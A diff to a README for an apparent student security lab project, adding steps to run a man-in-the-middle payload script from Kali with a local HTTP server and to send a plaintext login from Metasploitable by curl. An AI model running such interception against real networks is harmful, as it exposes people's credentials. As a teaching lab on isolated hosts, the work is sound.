@@ -1,8 +1,11 @@
 # 695-ET-Project-C
 N/A
 
-todo: screenshots plus commands.
-```py
+# How To Run
+After both Kali and Metasploitable are on public network and running:
+
+Kali Command:
+```bash
 (
 python3 -m http.server 8080 --bind 10.0.9.3 &
 server=$!
@@ -19,5 +22,10 @@ sudo python3 lab_mitm_payload.py \
 --enable-forwarding \
 --show-payloads
 )
+```
+Note: Make sure mitm.py is in the same directoy as your pwd.
 
+Metasploitable command:
+```bash
+curl -i -d "username=student&password=ChadsPasswordUnencrypted!" http://10.0.9.3:8080/login
 ```
